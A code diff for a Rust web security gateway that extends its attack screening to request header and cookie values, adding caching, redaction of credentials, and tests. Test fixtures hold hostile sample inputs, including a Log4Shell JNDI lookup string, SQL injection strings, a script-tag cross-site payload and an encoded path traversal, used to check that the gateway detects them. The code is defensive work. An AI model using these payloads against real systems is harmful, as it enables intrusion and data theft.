@@ -41,8 +41,9 @@ use crate::trace::{
     Place, cut, entry_trace, recent_trace, redacted_path, redacted_query, value_entry,
 };
 use crate::values::{
-    ExtractedRequest, ResponseFacts, ResponseValue, extract_request, extract_response_facts,
-    is_id_like, json_unescape, path_segment, percent_decode, value_kind,
+    ExtractedRequest, RequestValue, ResponseFacts, ResponseValue, extract_headers, extract_request,
+    extract_response_facts, is_header_at, is_id_like, json_unescape, path_segment, percent_decode,
+    value_kind,
 };
 
 /// Jev calls allowed per session per minute (docs/02 section 2.5).
@@ -90,6 +91,10 @@ pub struct RequestFacts<'a> {
     pub route: Option<&'a Resolved>,
     /// The request's header names, lower case, as the decision row keeps them.
     pub request_headers: &'a [String],
+    /// The request's headers with their values, names in lower case, one entry per occurrence. Only
+    /// a value with a special character becomes a request value (docs/01 section 1.3); the decision
+    /// row still keeps only the names (`request_headers`).
+    pub headers: &'a [(String, String)],
     /// The values of the method override headers the request carries (`X-HTTP-Method-Override`,
     /// `X-HTTP-Method`, `X-Method-Override`), one per occurrence, as sent (docs/07 section 7.9.18).
     /// Empty when the request has none.
@@ -824,24 +829,6 @@ impl<J: JevPort> Judge<J> {
         let tuning = Tuning::new(site, self.jev.default_timeout());
         let path = resolved.logical_path();
         let unplaceable = tuning.objects.judges_public_access() && !is_templatable(path);
-        let prepared_values: Vec<PreparedValue<'_>> = extracted
-            .values
-            .iter()
-            .map(|value| {
-                let digest = self.key.mac("value", value.value.as_bytes());
-                let placed = request_place(tuning.objects, request.method, path, &value.at);
-                let unplaced = !value.inert && unplaceable && placed.key.is_none();
-                let slot = placed.slot(request.method, path, &value.at);
-                let request_object = tuning.objects.class_of(&slot);
-                PreparedValue {
-                    digest,
-                    slot,
-                    request_object,
-                    access: placed.access,
-                    unplaced,
-                }
-            })
-            .collect();
         let site_entry = self.site(site.name());
         // A credential that no session holds starts its session from the JSON login response that
         // issued it, when one is held, on any path (docs/01 section 1.7). This runs before anything
@@ -884,6 +871,30 @@ impl<J: JevPort> Judge<J> {
             self.sync_store(before, &mut guard.store);
         }
         let unrecognized = credential_id.is_some() && session_id.is_none();
+        // The headers and cookies with a special character join the request values, except those
+        // this session already had allowed (docs/01 section 1.3).
+        let context = session_id.or_else(|| entry.map(|_| address));
+        self.add_header_values(&site_entry, context, site, request, &tuning, &mut extracted);
+        // A header or a cookie value is no object position: the map places nothing at it.
+        let prepared_values: Vec<PreparedValue<'_>> = extracted
+            .values
+            .iter()
+            .map(|value| {
+                let digest = self.key.mac("value", value.value.as_bytes());
+                let placed = request_place(tuning.objects, request.method, path, &value.at);
+                let unplaced =
+                    !value.inert && unplaceable && placed.key.is_none() && !is_header_at(&value.at);
+                let slot = placed.slot(request.method, path, &value.at);
+                let request_object = tuning.objects.class_of(&slot);
+                PreparedValue {
+                    digest,
+                    slot,
+                    request_object,
+                    access: placed.access,
+                    unplaced,
+                }
+            })
+            .collect();
         let cache_key = self.cache_key(request, resolved, &extracted.values, tuning.objects, admin);
         let function = function_view(
             tuning.objects,
@@ -1157,7 +1168,10 @@ impl<J: JevPort> Judge<J> {
                 key: value.key.as_deref(),
                 segment: path_segment(&value.at),
             };
-            let seen = session.lookup_digest(&prepared.digest);
+            // A header or cookie value is never matched against what the origin showed: it names
+            // no object, and an origin that reflects it proves nothing.
+            let header = is_header_at(&value.at);
+            let seen = session.lookup_digest(&prepared.digest).filter(|_| !header);
             // The state and the trace both take their sources from this one
             // ranking, so `seen_as[j]` and `sources[j]` always name the same origin.
             let ranked = seen
@@ -1186,7 +1200,7 @@ impl<J: JevPort> Judge<J> {
             );
             // A value no position governs is neither verified nor an attempt: the map cannot say
             // where it sits, so Jev decides it, and the trace labels it unplaced.
-            let verified = !value.inert && !unplaced && judged.verified;
+            let verified = !value.inert && !unplaced && !header && judged.verified;
             // An attempt goes to Jev marked as one; the gateway never allows it on its own.
             let attempt = judged.attempt.filter(|_| !value.inert && !unplaced);
             if !verified {
@@ -1487,6 +1501,15 @@ impl<J: JevPort> Judge<J> {
         {
             return;
         }
+        // The header and cookie values that were judged with the request are kept as well, so the
+        // same value does not call Jev again (docs/01 section 1.3).
+        let headers: Vec<Digest16> = turn
+            .extracted
+            .values
+            .iter()
+            .filter(|value| is_header_at(&value.at))
+            .map(|value| self.header_digest(value))
+            .collect();
         let mut guard = turn.site.lock();
         if session_id.is_none() && !guard.store.contains(&turn.address, request.now_ms) {
             guard = self.ensure_room_for(turn.site, guard, 1, request.now_ms);
@@ -1501,12 +1524,11 @@ impl<J: JevPort> Judge<J> {
             ),
         };
         if let Some(session) = session {
-            session.cache_allow(
-                *turn.cache_key,
-                request.now_ms,
-                tuning.cache_ms,
-                request_number(request.request_id),
-            );
+            let source = request_number(request.request_id);
+            session.cache_allow(*turn.cache_key, request.now_ms, tuning.cache_ms, source);
+            for digest in headers {
+                session.cache_allow(digest, request.now_ms, tuning.cache_ms, source);
+            }
         }
         self.sync_store(before, &mut guard.store);
     }
@@ -1567,6 +1589,55 @@ impl<J: JevPort> Judge<J> {
             return Err("JEV_CALL_LIMIT");
         }
         Ok(snapshot)
+    }
+
+    /// The key a header or cookie value that Jev allowed is kept under in the session's allow
+    /// cache: the position (which holds the header or cookie name) and the value.
+    fn header_digest(&self, value: &RequestValue) -> Digest16 {
+        self.key.mac(
+            "header-allow",
+            format!("{}\0{}", value.at, value.value).as_bytes(),
+        )
+    }
+
+    /// Appends the request's header and cookie values to `extracted`, leaving out each one the
+    /// session (or the address context of an entry request) already had allowed with the same name
+    /// and value, so a stable value does not call Jev on every request (docs/01 section 1.3).
+    fn add_header_values(
+        &self,
+        site_entry: &SiteEntry,
+        context: Option<Digest16>,
+        site: &SiteSpec,
+        request: &RequestFacts<'_>,
+        tuning: &Tuning<'_>,
+        extracted: &mut ExtractedRequest,
+    ) {
+        let found = extract_headers(request.headers, site.session(), tuning.secret_words);
+        if found.is_empty() {
+            return;
+        }
+        let digests: Vec<Digest16> = found
+            .iter()
+            .map(|value| self.header_digest(value))
+            .collect();
+        // With the allow cache off, an entry an earlier setting left in the session is not used.
+        let allowed: Vec<bool> = {
+            let mut guard = site_entry.lock();
+            let context = context.filter(|_| tuning.cache_ms > 0);
+            match context.and_then(|id| guard.store.existing(id, request.now_ms)) {
+                Some(session) => digests
+                    .iter()
+                    .map(|digest| session.cached_allow(digest, request.now_ms).is_some())
+                    .collect(),
+                None => vec![false; digests.len()],
+            }
+        };
+        extracted.values.extend(
+            found
+                .into_iter()
+                .zip(allowed)
+                .filter_map(|(value, allowed)| (!allowed).then_some(value)),
+        );
     }
 
     /// The allow cache key: the method, the logical path and the request values.
@@ -2861,6 +2932,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             request_id: "req_00000000000000000000000000000002",
             method: "GET",
             path,
@@ -3470,6 +3542,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("application/json"),
             body: br#"{"userId":"P-0000099"}"#,
@@ -3539,6 +3612,7 @@ mod tests {
                     route: None,
                     request_headers: &[],
                     method_overrides: &[],
+                    headers: &[],
                     method: "POST",
                     ..get(
                         "/api/session/renew",
@@ -3601,6 +3675,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/xml"),
             body,
@@ -3719,6 +3794,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/plain"),
             body: br#"{"patientId":"P-0000099"}"#,
@@ -3762,6 +3838,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/plain"),
             body: b"{\"patientId\":\"\\u0050-0000099\"}",
@@ -4537,6 +4614,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             path: "/login",
             content_type: Some("application/json"),
@@ -4568,6 +4646,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "GET",
             path: "/login",
             query: Some("name=Score%20Board"),
@@ -4578,6 +4657,7 @@ mod tests {
                 route: None,
                 request_headers: &[],
                 method_overrides: &[],
+                headers: &[],
                 now_ms: 1_000 + u64::from(index),
                 ..poll
             };
@@ -4591,6 +4671,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             query: Some("name=%27%20OR%201%3D1--"),
             now_ms: 9_000,
             ..poll
@@ -4613,6 +4694,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("application/json"),
             body: br#"{"patient":"42","patient":"7"}"#,
@@ -4696,6 +4778,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             client,
             ..get("/api/patients", Some("id=7"), None, 5_000)
         };
@@ -6256,6 +6339,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             request_id: RID,
             method: "POST",
             path: "/login",
@@ -6361,6 +6445,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("application/octet-stream"),
             body: b"\x00\x01data",
@@ -6721,6 +6806,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             path: "/login",
             content_type: Some("application/json"),
@@ -6788,6 +6874,7 @@ mod tests {
                     route: None,
                     request_headers: &[],
                     method_overrides: &[],
+                    headers: &[],
                     now_ms: 2_000,
                     ..request.clone()
                 },
@@ -7048,6 +7135,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             request_id: "req_00000000000000000000000000000003",
             method: "POST",
             path: "/api/patients/7/notes",
@@ -9051,6 +9139,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/7005", "doctor-a", 1_000)
                 },
             )
@@ -9127,6 +9216,7 @@ mod tests {
                     &site,
                     &RequestFacts {
                         method_overrides: &overrides,
+                        headers: &[],
                         ..call_as(
                             "POST",
                             "/api/patients/7005",
@@ -9439,6 +9529,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/8", "doctor-a", 3_000)
                 },
             )
@@ -9469,6 +9560,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/8", "doctor-a", 1_000)
                 },
             )
@@ -9963,6 +10055,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("GET", "/api/admin/reports", "root", 1_000)
                 },
             )
@@ -10068,6 +10161,7 @@ mod tests {
         let overrides = ["DELETE".to_owned()];
         let request = RequestFacts {
             method_overrides: &overrides,
+            headers: &[],
             ..call_as("POST", "/api/patients/7005", "doctor-a", 1_000)
         };
         let first = judge.judge(&site, &request).await;
@@ -10090,6 +10184,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/7005", "doctor-a", 2_000)
                 },
             )
@@ -10496,6 +10591,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/plain"),
             body: body.as_bytes(),
@@ -12196,5 +12292,363 @@ mod tests {
         let new = judge.session_key(emr.name(), NEW);
         assert!(guard.store.contains(&old, 2_000));
         assert!(guard.store.contains(&new, 2_000));
+    }
+
+    /// The headers of a request as the gateway hands them over.
+    fn pairs(list: &[(&str, &str)]) -> Vec<(String, String)> {
+        list.iter()
+            .map(|(name, value)| ((*name).to_owned(), (*value).to_owned()))
+            .collect()
+    }
+
+    /// `GET /api/patients` by the session `alice` with `headers`.
+    fn with_headers(headers: &[(String, String)], now_ms: u64) -> RequestFacts<'_> {
+        RequestFacts {
+            headers,
+            ..get("/api/patients", None, Some("alice"), now_ms)
+        }
+    }
+
+    #[tokio::test]
+    async fn ordinary_browser_headers_are_not_request_values() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[
+            ("host", "emr.test"),
+            (
+                "user-agent",
+                "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
+            ),
+            (
+                "accept",
+                "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            ),
+            ("accept-language", "zh-CN,zh;q=0.9,en;q=0.8"),
+            ("referer", "https://emr.test/app/patients?page=2"),
+            (
+                "sec-ch-ua",
+                "\"Chromium\";v=\"126\", \"Not;A=Brand\";v=\"24\"",
+            ),
+            ("if-none-match", "W/\"abc\""),
+            ("cookie", "SID=alice; theme=dark; lang=zh-CN"),
+        ]);
+        let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert!(verdict.forward);
+        assert_eq!(verdict.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 0);
+        assert!(
+            verdict
+                .record
+                .trace
+                .values
+                .iter()
+                .all(|value| !value.at.starts_with("header.") && !value.at.starts_with("cookie."))
+        );
+    }
+
+    #[tokio::test]
+    async fn an_injected_header_or_cookie_value_is_judged_and_refused() {
+        let cases = [
+            ("user-agent", "${jndi:ldap://x/a}", "header.user-agent"),
+            ("x-forwarded-for", "1' OR '1'='1", "header.x-forwarded-for"),
+            ("referer", "https://emr.test/a?q=%27", "header.referer"),
+            ("cookie", "SID=alice; theme=<script>", "cookie.theme"),
+        ];
+        for (name, value, at) in cases {
+            let fake = FakeJev::new();
+            let judge = judge(&fake);
+            let site = site("");
+            confirm(&judge, &site, "alice");
+            let headers = pairs(&[(name, value)]);
+            // Judged benign: the value went to Jev, as a header, and the request goes through.
+            let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+            assert!(verdict.forward, "{at}");
+            assert_eq!(fake.calls(), 1, "{at}");
+            let state = &fake.sent()[0];
+            assert!(state.contains(&format!(r#""at":"{at}""#)), "{at}: {state}");
+            assert!(state.contains(r#""kind":"header""#), "{at}: {state}");
+            let shown = verdict
+                .record
+                .trace
+                .values
+                .iter()
+                .find(|item| item.at == at)
+                .unwrap();
+            assert!(!shown.verified);
+            // Judged an attack: the request is refused.
+            let fake = FakeJev::new();
+            fake.answer("ALLOW", "ATTACK");
+            let judge = self::judge(&fake);
+            let site = self::site(r#","mode":"enforce""#);
+            confirm(&judge, &site, "alice");
+            let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+            assert!(!verdict.forward, "{at}");
+            assert_eq!(verdict.record.decision_path, DecisionPath::JevDeny, "{at}");
+        }
+    }
+
+    #[tokio::test]
+    async fn headers_that_carry_credentials_never_reach_a_state_or_a_trace() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        // The session's own cookie holds a special character too, so only the exemption of the
+        // credential cookie keeps it out.
+        confirm(&judge, &site, "al'ice");
+        // Every one of them holds a special character, so only the name keeps it out.
+        let headers = pairs(&[
+            ("authorization", "Bearer \"abc'def\""),
+            ("proxy-authorization", "Basic 'x'"),
+            ("x-api-token", "tok'en-1"),
+            ("sec-fetch-site", "a'b"),
+            ("if-match", "\"etag'1\""),
+            ("content-type", "text/x'y"),
+            ("cookie", "SID=al'ice; csrf_token=t'k; remember_me=ok"),
+            // Not special, so not a value either.
+            ("x-trace", "plain"),
+            // The one value that is judged, to make the call that the others would show in.
+            ("x-probe", "p'q"),
+        ]);
+        let request = RequestFacts {
+            headers: &headers,
+            ..get("/api/patients", None, Some("al'ice"), 1_000)
+        };
+        let verdict = judge.judge(&site, &request).await;
+        assert_eq!(fake.calls(), 1);
+        let state = fake.sent()[0].clone();
+        let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+        for secret in [
+            "abc'def", "Basic", "tok'en-1", "etag'1", "t'k", "al'ice", "x'y",
+        ] {
+            assert!(!state.contains(secret), "state shows {secret}: {state}");
+            assert!(!trace.contains(secret), "trace shows {secret}: {trace}");
+        }
+        assert!(state.contains("p'q"));
+    }
+
+    #[tokio::test]
+    async fn secret_query_pairs_in_a_url_header_reach_neither_a_state_nor_a_trace() {
+        use crate::state::REDACTED;
+        // The other pair of the same `Referer` still carries an injection, so Jev is asked about it.
+        let referers = [
+            "https://app.test/login?password=hunter2&note=%27",
+            "https://app.test/login?note=%27&api_token=hunter2#frag",
+            "https://app.test/login?pass%77ord=hunter2&note=%27",
+            "https://app.test/login?note=%27#access_token=hunter2",
+        ];
+        for referer in referers {
+            let fake = FakeJev::new();
+            let judge = judge(&fake);
+            let site = site("");
+            confirm(&judge, &site, "alice");
+            let headers = pairs(&[("referer", referer)]);
+            let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+            assert_eq!(fake.calls(), 1, "{referer}");
+            let state = fake.sent()[0].clone();
+            let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+            for text in [&state, &trace] {
+                assert!(!text.contains("hunter2"), "{referer} shown: {text}");
+            }
+            assert!(state.contains("header.referer"), "{state}");
+            assert!(state.contains(REDACTED), "{state}");
+            assert!(state.contains("note=%27"), "{state}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_cookie_named_like_the_session_cookie_in_another_case_is_judged() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "al'ice");
+        let headers = pairs(&[("cookie", "SID=al'ice; sid=<script>alert(1)</script>")]);
+        let request = RequestFacts {
+            headers: &headers,
+            ..get("/api/patients", None, Some("al'ice"), 1_000)
+        };
+        let verdict = judge.judge(&site, &request).await;
+        assert_eq!(fake.calls(), 1);
+        let state = fake.sent()[0].clone();
+        let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+        for text in [&state, &trace] {
+            assert!(!text.contains("al'ice"), "{text}");
+        }
+        assert!(state.contains("cookie.sid"), "{state}");
+        assert!(state.contains("<script>"), "{state}");
+    }
+
+    #[tokio::test]
+    async fn a_percent_encoded_credential_in_a_header_reaches_neither_a_state_nor_a_trace() {
+        use crate::state::REDACTED;
+        // The session credential repeated in a `Referer` that also carries an injection: the
+        // credential holds characters that a URL encodes, and the header holds it in any of the
+        // forms a client or a proxy may write it in.
+        let cases = [
+            ("abc+Zq9v7K2m", "abc%2BZq9v7K2m"),
+            ("abc+Zq9v7K2m", "abc%2bZq9v7K2m"),
+            ("abc+Zq9v7K2m", "abc%252BZq9v7K2m"),
+            ("abc+Zq9v7K2m", "abc+Zq9v7K2m"),
+            ("ab/c=Zq9v7K2m", "ab%2Fc%3DZq9v7K2m"),
+            ("ab/c=Zq9v7K2m", "ab%2fc%3dZq9v7K2m"),
+            ("a b+Zq9v7K2m", "a%20b%2BZq9v7K2m"),
+        ];
+        for (credential, encoded) in cases {
+            let fake = FakeJev::new();
+            let judge = judge(&fake);
+            let site = site("");
+            confirm(&judge, &site, credential);
+            let referer = format!("https://app.test/page?sid={encoded}&note=%27");
+            let headers = pairs(&[("referer", &referer), ("x-probe", "p'q")]);
+            let request = RequestFacts {
+                headers: &headers,
+                ..get("/api/patients", None, Some(credential), 1_000)
+            };
+            let verdict = judge.judge(&site, &request).await;
+            assert_eq!(fake.calls(), 1, "{encoded}");
+            let state = fake.sent()[0].clone();
+            let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+            for text in [&state, &trace] {
+                assert!(!text.contains("Zq9v7K2m"), "{encoded} shown: {text}");
+            }
+            // The header with the credential is shown redacted, and the other value is judged.
+            assert!(state.contains("header.referer"), "{state}");
+            assert!(state.contains(REDACTED), "{state}");
+            assert!(state.contains("p'q"), "{state}");
+        }
+    }
+
+    #[tokio::test]
+    async fn the_credential_header_of_a_site_is_not_read() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = SiteSpec::from_json(
+            r#"{"name":"emr","hosts":["emr.test"],"origin":"http://o:1","session":{"header":"X-Auth"},
+               "entries":["/login","/api/patients"]}"#,
+        )
+        .unwrap();
+        confirm(&judge, &site, "alice'1");
+        let headers = pairs(&[("x-auth", "alice'1")]);
+        let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert_eq!(verdict.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn an_allowed_header_value_is_not_asked_again_in_the_session() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[("cookie", "SID=alice; theme=\"dark\"")]);
+        let first = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert_eq!(first.record.decision_path, DecisionPath::JevAllow);
+        assert_eq!(fake.calls(), 1);
+        // The same value on another request: it is no request value any more.
+        let other = RequestFacts {
+            headers: &headers,
+            ..get("/api/home", None, Some("alice"), 2_000)
+        };
+        let second = judge.judge(&site, &other).await;
+        assert_eq!(second.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 1);
+        // Another value of the same cookie is judged.
+        let changed = pairs(&[("cookie", "SID=alice; theme=\"light\"")]);
+        let third = judge
+            .judge(
+                &site,
+                &RequestFacts {
+                    headers: &changed,
+                    ..get("/api/home", None, Some("alice"), 3_000)
+                },
+            )
+            .await;
+        assert_eq!(third.record.decision_path, DecisionPath::JevAllow);
+        assert_eq!(fake.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn a_cached_header_allow_is_not_used_once_the_allow_cache_is_off() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let cached = site("");
+        confirm(&judge, &cached, "alice");
+        let headers = pairs(&[("cookie", "SID=alice; theme=\"dark\"")]);
+        let request = |now| RequestFacts {
+            headers: &headers,
+            ..get("/api/home", None, Some("alice"), now)
+        };
+        judge.judge(&cached, &request(1_000)).await;
+        assert_eq!(fake.calls(), 1);
+        let second = judge.judge(&cached, &request(2_000)).await;
+        assert_eq!(second.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 1);
+        // The same site (and so the same session store) with the cache turned off: the entry the
+        // cache left behind is not unexpired-and-trusted, the value goes to Jev again.
+        let uncached = site(r#","advanced":{"allow_cache_minutes":0}"#);
+        let third = judge.judge(&uncached, &request(3_000)).await;
+        assert_eq!(third.record.decision_path, DecisionPath::JevAllow);
+        assert_eq!(fake.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn the_request_cache_key_covers_the_header_values() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let first = pairs(&[("user-agent", "a'1")]);
+        let second = pairs(&[("user-agent", "a'2")]);
+        judge.judge(&site, &with_headers(&first, 1_000)).await;
+        assert_eq!(fake.calls(), 1);
+        // The same request with another header value is not the allowed one.
+        judge.judge(&site, &with_headers(&second, 2_000)).await;
+        assert_eq!(fake.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn a_refused_header_value_is_judged_again_on_every_request() {
+        let fake = FakeJev::new();
+        fake.answer("ALLOW", "ATTACK");
+        let judge = judge(&fake);
+        let site = site(r#","mode":"enforce""#);
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[("user-agent", "${jndi:ldap://x/a}")]);
+        for round in 1..=3_u64 {
+            let verdict = judge
+                .judge(&site, &with_headers(&headers, round * 1_000))
+                .await;
+            assert!(!verdict.forward);
+        }
+        assert_eq!(fake.calls(), 3);
+    }
+
+    #[tokio::test]
+    async fn a_header_value_with_encoded_special_characters_counts() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[("x-note", "..%2f..%2fetc")]);
+        judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert_eq!(fake.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn a_long_header_value_is_judged_in_pieces() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let long = format!("{}'", "a".repeat(1_500));
+        let headers = pairs(&[("x-long", long.as_str())]);
+        judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert!(fake.calls() >= 1);
+        assert!(
+            fake.sent()
+                .iter()
+                .any(|state| state.contains(r#""part":""#))
+        );
     }
 }
